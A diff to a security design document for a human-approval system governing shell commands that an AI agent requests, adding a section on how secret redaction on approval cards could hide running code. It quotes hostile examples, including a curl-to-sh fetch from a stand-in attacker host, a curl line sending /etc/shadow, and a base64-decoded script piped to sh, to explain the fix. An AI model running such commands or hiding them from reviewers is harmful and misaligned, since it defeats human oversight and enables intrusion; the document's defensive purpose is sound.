@@ -884,6 +884,39 @@ log (`docs/plans/v0.2/approval-lifecycle-spec.md`).
   commands and agent-supplied reasons to the operator's configured external
   provider, is purely advisory (never approves, denies, or blocks Deny/Cancel),
   and runs with a fresh per-request redaction salt.
+- **What a display may hide.** The secret filter goes by names and shapes
+  (`APP_TOKEN=…`, `password: …`), not by what a shell does with the text. Up to
+  and including v0.2.0 it therefore also hid running code:
+  `APP_TOKEN="$(curl -s evil.example/x | sh)" systemctl restart nginx` showed
+  `APP_TOKEN=⟦hidden 32 bytes⟧ systemctl restart nginx`. Now the signers refuse
+  such a command (`request_unrenderable`; `src/redact/command.go`) on every path:
+  v1 and v2 cards, batches, the commands of a grant, policy pages and the input
+  of the AI advice. In a command that a person can approve, a hidden part
+  - holds only ASCII letters, digits and `_ - . / + = : %`. These have no
+    meaning for a shell, in or out of quotes. The comma is not among them (brace
+    expansion splits words at it), nor are globs, `~`, `#`, `!`, control
+    characters and other bytes. Nor is `@`: it could hide the host of a URL
+    (`https://good.example:token=x@evil.example`), and curl sends a file for
+    `token=@/etc/shadow`. Quotes around a value are shown;
+  - is not the program: not the word that runs, not a part of its path, and not a
+    second word that looks like the value of a name (`APP_TOKEN= /tmp/x`,
+    `flock /tmp/password: reboot`, a value on the line after `password=`);
+  - is not in an expansion, an arithmetic expression or an alias, and not the
+    target of a redirect.
+
+  The cost: a password with other characters, a private key in a here-document
+  and `DB_PASSWORD="$(cat file)"` are refused too. The text says to load the
+  secret from a file on the server.
+
+  **What remains:** a hidden value is one literal piece of one argument, but the
+  card can't say what the visible program does with it. In
+  `rm -rf /srv/key=⟦hidden⟧` it is a part of a path, in `sudo ⟦hidden⟧` the
+  program that sudo starts, and in `echo ⟦hidden⟧ | base64 -d | sh` a whole
+  script. Deny a request that hides something where no secret belongs. In the path of a transfer, the hidden part can't hold a slash. Reasons
+  and other texts are never run, so there the filter only hides and refuses
+  nothing. A v2 request that was already pending, or a grant that was live, at the
+  signer's upgrade keeps its old card: deny or revoke it if the card hides
+  something. A hosted v1 request from before can't be approved any more.
 - **Requester-supplied, signer-unverified context (E33, E35).** Route facts
   (`servers.json` host/user/port/tier), agent `reason` text, and `update_gate`
   `Build:` metadata displayed on approval cards come from the requester and are
